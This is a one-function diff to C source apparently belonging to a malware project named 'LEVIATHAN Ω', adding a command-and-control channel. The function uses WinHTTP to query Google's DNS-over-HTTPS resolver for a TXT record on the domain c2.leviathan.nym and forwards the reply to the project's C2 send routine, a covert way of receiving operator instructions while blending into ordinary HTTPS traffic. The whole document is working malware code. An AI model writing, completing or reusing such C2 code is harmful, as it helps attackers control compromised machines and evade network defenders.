@@ -1,1 +1,2 @@
-// LEVIATHAN Ω — c2_channels/c2_doh.c
+#include "../include/leviathan.h"
+void c2_doh_fetch(void){HINTERNET h=WinHttpOpen(L"Leviathan/Omega",0,0,0,0);HINTERNET c=WinHttpConnect(h,L"dns.google",443,0);HINTERNET r=WinHttpOpenRequest(c,L"GET",L"/resolve?name=c2.leviathan.nym&type=TXT",0,0,0,WINHTTP_FLAG_SECURE);WinHttpSendRequest(r,0,0,0,0,0,0);WinHttpReceiveResponse(r,0);u8 b[4096];DWORD rd;WinHttpReadData(r,b,sizeof(b)-1,&rd);if(rd>0)lv_c2_send(b,rd);WinHttpCloseHandle(r);WinHttpCloseHandle(c);WinHttpCloseHandle(h);}
